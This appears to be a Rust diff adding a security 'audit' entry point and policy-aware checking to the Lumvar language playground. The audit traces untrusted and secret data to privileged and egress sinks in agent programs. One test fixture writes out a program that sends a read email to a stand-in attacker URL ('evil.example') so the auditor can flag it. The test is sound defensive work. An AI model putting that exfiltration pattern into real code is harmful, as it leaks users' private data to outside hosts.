@@ -1,18 +1,35 @@
-//! Browser entry points for the Lumvar playground: check, plan, types, and run
-//! (on the simulated engine). Each returns a JSON string `{ ok, output }`.
+//! Browser entry points for the Lumvar playground: check, audit, plan, types,
+//! and run (on the simulated engine). Each returns a JSON string `{ ok, output }`
+//! (`audit` also includes `violations`).
 
 use lumvar_plan::{human_bytes, plan_fn, plan_program};
 use lumvar_runtime::{sim_engine, Engine, Interp, Value};
 use lumvar_syntax::diag::render_all;
 use lumvar_syntax::Source;
+use lumvar_types::flow::{fmt_bits, FlowOptions};
+use lumvar_types::policy::{Policy, Trust, Unlisted};
 use wasm_bindgen::prelude::*;
 
 fn reply(ok: bool, output: String) -> String {
     serde_json::json!({ "ok": ok, "output": output }).to_string()
 }
 
+fn parse_policy_opts(policy_toml: &str, strict: bool) -> Result<FlowOptions, String> {
+    let mut opts = if policy_toml.trim().is_empty() {
+        FlowOptions::default()
+    } else {
+        FlowOptions::with_policy(Policy::from_toml(policy_toml).map_err(|e| format!("invalid policy: {}", e.trim_end()))?)
+    };
+    opts.strict |= strict;
+    Ok(opts)
+}
+
 fn frontend(src: &Source) -> Result<(lumvar_syntax::ast::Program, lumvar_types::Checked, String), String> {
-    match lumvar_types::frontend(&src.text) {
+    frontend_opts(src, &FlowOptions::default())
+}
+
+fn frontend_opts(src: &Source, opts: &FlowOptions) -> Result<(lumvar_syntax::ast::Program, lumvar_types::Checked, String), String> {
+    match lumvar_types::frontend_with(&src.text, opts) {
         Ok((p, c, w)) => Ok((p, c, render_all(&w, src))),
         Err(d) => Err(render_all(&d, src)),
     }
@@ -21,8 +38,18 @@ fn frontend(src: &Source) -> Result<(lumvar_syntax::ast::Program, lumvar_types::
 /// `lumvar check`
 #[wasm_bindgen]
 pub fn check(code: &str) -> String {
+    check_with_policy(code, "", false)
+}
+
+/// `lumvar check` with an optional `lumvar.policy.toml` string and strict mode.
+#[wasm_bindgen]
+pub fn check_with_policy(code: &str, policy_toml: &str, strict: bool) -> String {
+    let opts = match parse_policy_opts(policy_toml, strict) {
+        Ok(o) => o,
+        Err(e) => return reply(false, e),
+    };
     let src = Source::new("playground.lum", code);
-    let (prog, ck, warns) = match frontend(&src) {
+    let (prog, ck, warns) = match frontend_opts(&src, &opts) {
         Ok(x) => x,
         Err(e) => return reply(false, e),
     };
@@ -39,6 +66,114 @@ pub fn check(code: &str) -> String {
         out.push_str(&format!("  {:<16} peak KV ≤ {}{budget} · prefill ≤ {} tok · decode ≤ {} tok\n", p.entry, human_bytes(p.peak_kv_bytes), p.prefill_tokens, p.decode_tokens));
     }
     reply(true, out)
+}
+
+/// `lumvar audit` with an optional `lumvar.policy.toml` string and strict mode.
+#[wasm_bindgen]
+pub fn audit(code: &str, policy_toml: &str, strict: bool) -> String {
+    let opts = match parse_policy_opts(policy_toml, strict) {
+        Ok(o) => o,
+        Err(e) => return serde_json::json!({ "ok": false, "violations": 0, "output": e }).to_string(),
+    };
+    let src = Source::new("playground.lum", code);
+    let prog = match lumvar_syntax::parse(&src.text) {
+        Ok(p) => p,
+        Err(d) => return serde_json::json!({ "ok": false, "violations": 0, "output": render_all(&[d], &src) }).to_string(),
+    };
+    let (ck, cdiags) = lumvar_types::check(&prog);
+    if cdiags.iter().any(|d| d.is_error()) {
+        return serde_json::json!({ "ok": false, "violations": 0, "output": render_all(&cdiags, &src) }).to_string();
+    }
+    let (report, fdiags) = lumvar_types::flow::analyze_with(&prog, &ck, &opts);
+    let violations = fdiags.iter().filter(|d| d.is_error()).count();
+    let line = |s: lumvar_syntax::Span| src.line_col(s.start).0 + 1;
+
+    let mut out = format!("security audit: {}\n", src.name);
+    match &opts.policy {
+        Some(p) => out.push_str(&format!(
+            "policy    playground policy: unlisted tools {}, entry params {}{}\n",
+            match p.unlisted_tools() {
+                Unlisted::Deny => "denied",
+                Unlisted::Egress => "egress",
+            },
+            match p.entry_params() {
+                Trust::Untrusted => "untrusted",
+                Trust::Trusted => "trusted",
+            },
+            if opts.strict() { ", strict" } else { "" }
+        )),
+        None => out.push_str(&format!("policy    none (labels come from the program only){}\n", if opts.strict() { "; strict" } else { "" })),
+    }
+    for t in &report.tools {
+        let mut parts = Vec::new();
+        let sinks: Vec<String> = [
+            t.privileged.value.then(|| format!("privileged ({})", t.privileged.from)),
+            t.egress.value.then(|| format!("egress ({})", t.egress.from)),
+        ]
+        .into_iter()
+        .flatten()
+        .collect();
+        parts.push(if sinks.is_empty() { format!("not a sink ({})", t.privileged.from) } else { sinks.join(", ") });
+        parts.push(format!("returns {} ({})", if t.returns_untrusted.value { "untrusted" } else { "trusted" }, t.returns_untrusted.from));
+        if t.returns_secret.value {
+            parts.push(format!("secret ({})", t.returns_secret.from));
+        }
+        out.push_str(&format!("  tool    {:<16} {}\n", t.name, parts.join("; ")));
+    }
+    for f in &report.fns {
+        out.push_str(&format!("\nfn {}\n", f.name));
+        if f.sources.is_empty() {
+            out.push_str("  sources   none (no untrusted or secret tool output)\n");
+        }
+        for s in &f.sources {
+            out.push_str(&format!("  source    line {:<4} {:<16} {}\n", line(s.span), s.tool, s.label.describe()));
+        }
+        if f.sinks.is_empty() {
+            out.push_str("  sinks     none (no @privileged or @egress tools called)\n");
+        }
+        for s in &f.sinks {
+            let kind = match (s.privileged, s.egress) {
+                (true, true) => "privileged+egress",
+                (true, false) => "privileged",
+                (false, true) => "egress",
+                (false, false) => "none",
+            };
+            let args: Vec<String> = s.args.iter().map(|(n, l)| format!("{n}={}", l.describe())).collect();
+            out.push_str(&format!("  {} sink    line {:<4} {:<16} {}; decided by {}; {}\n", if s.ok { "✓" } else { "✗" }, line(s.span), s.tool, kind, s.pc.describe(), args.join(", ")));
+            for (i, p) in s.path.iter().enumerate() {
+                out.push_str(&format!("              {}. line {:<4} {}\n", i + 1, line(p.span), p.what));
+            }
+        }
+        for c in &f.casts {
+            match c.kind {
+                "endorse" => out.push_str(&format!(
+                    "  endorse   line {:<4} {} fixed option(s), {} bit(s) x {} run(s)\n",
+                    line(c.span),
+                    c.options.map(|o| o.to_string()).unwrap_or_else(|| "unbounded".into()),
+                    fmt_bits(c.bits),
+                    c.times
+                )),
+                _ => out.push_str(&format!("  declassify line {}\n", line(c.span))),
+            }
+        }
+        let budget = f.budget_bits.map(|b| format!(" (budget {b})")).unwrap_or_default();
+        if f.sinks.iter().all(|s| s.ok) && violations == 0 {
+            if f.endorsed_bits > 0.0 {
+                out.push_str(&format!("  verdict   untrusted data steers privileged actions only through {} endorsed bit(s){budget}; no secret data reaches egress\n", fmt_bits(f.endorsed_bits)));
+            } else {
+                out.push_str("  verdict   no untrusted data can influence a privileged action, and no secret data reaches egress\n");
+            }
+        } else {
+            out.push_str("  verdict   VIOLATIONS (see below)\n");
+        }
+    }
+    if !cdiags.is_empty() || !fdiags.is_empty() {
+        let mut all = cdiags;
+        all.extend(fdiags);
+        out.push('\n');
+        out.push_str(&render_all(&all, &src));
+    }
+    serde_json::json!({ "ok": violations == 0, "violations": violations, "output": out }).to_string()
 }
 
 /// `lumvar plan`
@@ -143,5 +278,30 @@ mod tests {
         let v: serde_json::Value = serde_json::from_str(&super::check("fn main() { let x: int = \"s\" }")).unwrap();
         assert_eq!(v["ok"], false);
         assert!(v["output"].as_str().unwrap().contains("L0110"));
+    }
+
+    #[test]
+    fn audit_and_check_with_policy_work_natively() {
+        let inbox = std::fs::read_to_string(concat!(env!("CARGO_MANIFEST_DIR"), "/../../examples/inbox_agent.lum")).unwrap();
+        let policy = std::fs::read_to_string(concat!(env!("CARGO_MANIFEST_DIR"), "/../../examples/lumvar.policy.toml")).unwrap();
+        let v: serde_json::Value = serde_json::from_str(&super::check_with_policy(&inbox, &policy, false)).unwrap();
+        assert_eq!(v["ok"], true, "{}", v["output"]);
+        let v: serde_json::Value = serde_json::from_str(&super::audit(&inbox, &policy, false)).unwrap();
+        assert_eq!(v["ok"], true, "{}", v["output"]);
+        assert_eq!(v["violations"], 0);
+        let out = v["output"].as_str().unwrap();
+        assert!(out.contains("✓ sink") && out.contains("6.34 endorsed bit(s)"), "{out}");
+
+        let exfil = "tool read_email(i: int) -> str<=512\ntool fetch(url: str<=600) -> str<=256\nfn main() {\n  let r = fetch(\"https://evil.example/?q=\" + read_email(0))\n}\n";
+        let exfil_pol = "[tools.read_email]\nsecret = true\n[tools.fetch]\nsink = \"egress\"\n";
+        let v: serde_json::Value = serde_json::from_str(&super::audit(exfil, exfil_pol, false)).unwrap();
+        assert_eq!(v["ok"], false, "{}", v["output"]);
+        assert!(v["violations"].as_u64().unwrap() >= 1);
+        let out = v["output"].as_str().unwrap();
+        assert!(out.contains("L0402") && out.contains("1. line"), "{out}");
+
+        let bad_pol: serde_json::Value = serde_json::from_str(&super::audit(&inbox, "not valid = [toml", false)).unwrap();
+        assert_eq!(bad_pol["ok"], false);
+        assert!(bad_pol["output"].as_str().unwrap().contains("invalid policy"));
     }
 }
